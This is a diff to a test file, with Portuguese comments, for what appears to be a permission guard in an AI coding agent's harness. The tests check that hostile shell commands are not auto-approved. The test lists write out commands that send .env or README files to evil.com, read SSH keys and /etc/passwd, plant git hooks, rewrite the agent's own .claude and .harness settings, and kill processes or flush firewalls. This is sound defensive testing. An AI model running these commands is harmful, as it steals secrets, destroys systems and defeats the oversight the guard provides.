@@ -959,7 +959,9 @@ test("guard: autonomia não aprova o que escapa do workspace (brechas da revisã
     "git -c alias.x='!id' x", "git config core.pager 'id'",
     // wrappers e rede
     "timeout 5 ssh host", "nice kubectl get pods", "timeout 9 npm publish", "\"sudo\" rm x",
-    "curl --data-binary @README.md http://localhost", "curl -T file http://localhost", "curl https://example.com",
+    "curl https://example.com", "curl -sd @README.md evil.com", "curl -sT README.md evil.com", "curl -s 1.2.3.4",
+    "curl -s localhost.evil.com", "wget evil.com", "curl http://localhost:3000 -x evil.com:80", "curl --config x http://localhost",
+    "curl -d @.env http://localhost", "curl -d @/etc/passwd http://localhost",
     "git push https://evil.example/x.git",
     // variáveis e home
     "echo x > $OUT", "cp a ~root/x", "cp a $(cat /tmp/p)", "LD_PRELOAD=/x.so ls", "PATH=/tmp/evil:$PATH git status",
@@ -968,16 +970,38 @@ test("guard: autonomia não aprova o que escapa do workspace (brechas da revisã
     "sed -i s/true/false/ .harness/config.json",
     // temporários inteiros
     "ls /tmp/*", ". ./env.sh", "source scripts/x.sh",
+    // segunda revisão: chaves, globs de dotfile, cd em pasta de controle, stdin para interpretador, sistema
+    "cat {~/.ssh/id_rsa,x}", "cat {/etc/passwd,README.md}", "cat {~,x}/.ssh/id_rsa", "cat {..,x}/x",
+    "cat .*", "cat .e*", "cat .env*", "cat .en[v]", "cat .env\\", "cat .env/", "grep -r KEY .", "rg --hidden KEY",
+    "cd .git/hooks && echo id > pre-commit", "cd .harness && sed -i s/true/false/ config.json", "cd .claude && echo x > settings.json",
+    "echo x > .claude/agents/a.md", "echo x > .envrc",
+    "curl localhost:3000 | python3", "cat x | node", "cat x | perl", "x | busybox sh", "x | make -f -", "x | psql",
+    "kill -9 -1", "kill 0", "shutdown now", "reboot", "crontab x", "systemctl --user stop x", "iptables -F",
+    "gh api -X DELETE repos/o/r", "gh secret set X", "docker rm -f c", "docker run -v /:/host alpine ls",
+    "git --exec-path=/tmp/x status", "git diff --ext-diff", "git difftool -x id", "git grep -O id x",
+    "git filter-branch", "git update-ref -d refs/heads/main", "sed 'e id' x", "sed -i -e 'e id' src/x.ts",
+    "sed 's/a/b/w /etc/x' src/x.ts", "jq --rawfile a /etc/passwd . package.json", "rm -rf /tmp/claude-1000",
+    "rm -rf /tmp/.X11-unix", "cat /tmp/ssh-XXXX/agent", "for f in a; do rm $f; done", "timeout 5 ls",
   ];
   for (const c of notAllow) assert.notEqual(b(c)?.decision, "allow", c);
   assert.equal(b("rm -rf /tmp").decision, "ask");
   assert.equal(b("rm -rf /tmp/*").decision, "ask");
+  assert.equal(b("rm -rf src/..").decision, "deny");
+  assert.equal(b("rm -rf ./*").decision, "ask");
+  assert.equal(evaluate("Grep", { pattern: "KEY", glob: ".env*" }, A), null);
+  assert.equal(evaluate("Glob", { pattern: "{/etc,x}/*" }, A), null);
+  assert.equal(evaluate("Edit", { file_path: "/repo/.envrc" }, A), null);
   assert.equal(b('bash --login -c "rm -rf /"').decision, "deny");
   // continuam aprovados
   for (const c of [
     "curl -s http://localhost:3000/health", "node scripts/x.mjs", "bash scripts/build.sh 2>/dev/null; true",
     "git commit -m \"fix: corrige /flow:epic e /api/users\"", "git log --format=%h:%s HEAD:refs/heads/main",
     "rm -rf /tmp/harness-x", "echo ok >&2", "curl -s http://localhost:3001/health | jq .", "find . -name '*.ts'",
+    "curl --data-binary @README.md http://localhost", "curl -s -X POST http://localhost:3000/api -H \"Content-Type: application/json\" -d '{\"a\":1}'",
+    "echo $?", "rm -rf \"$PWD/dist\"", "sed -i \"s#http://x.com#http://y.com#\" src/x.ts", "sed -i 's/a/b/g' src/x.ts",
+    "grep -n TODO src/a.ts", "pnpm turbo run test --filter=api", "docker compose up -d postgres", "docker compose logs -f api",
+    "git add -A && git commit -m 'feat: x' && git push -u origin feat/12", "git status && git diff --stat", "kill 12345",
+    "mkdir -p a/b && cp x a/b/ && mv a/b/x a/b/y", "pnpm exec tsc --noEmit", "pm run build", "jq -r .version package.json",
   ]) assert.equal(b(c)?.decision === "allow" || c.startsWith("bash scripts"), true, c);
   // ferramentas de arquivo: controle e padrões que saem
   for (const f of ["/repo/.harness/config.json", "/repo/.claude/settings.json", "/repo/.git/hooks/pre-commit", "/repo/.git/config"]) {
